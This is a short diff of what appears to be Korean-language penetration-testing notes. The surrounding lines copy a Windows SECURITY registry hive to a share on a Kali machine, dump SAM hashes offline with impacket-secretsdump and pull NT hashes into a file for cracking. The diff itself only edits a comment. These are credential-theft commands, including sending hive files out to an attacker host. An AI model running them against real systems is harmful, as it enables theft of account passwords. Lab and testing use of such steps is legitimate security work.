@@ -73,7 +73,7 @@ copy C:\Temp\security.hive \\<칼리IP>\share\
 cd /tmp/loot
 impacket-secretsdump -sam sam.hive -system system.hive -security security.hive LOCAL | tee secretsdump.txt
 
-# SAM 출력의 네 번째 필드(NT 해시)를 hashes.txt에 저장
+# SAM 출력의 네 번째 필드(NT 해시)를 hashes.txt에 저장 - : 과 ::: 사이 문자열만
 awk -F: '$2 ~ /^[0-9]+$/ && length($4) == 32 { print $4 }' secretsdump.txt > hashes.txt
 
 # 크랙
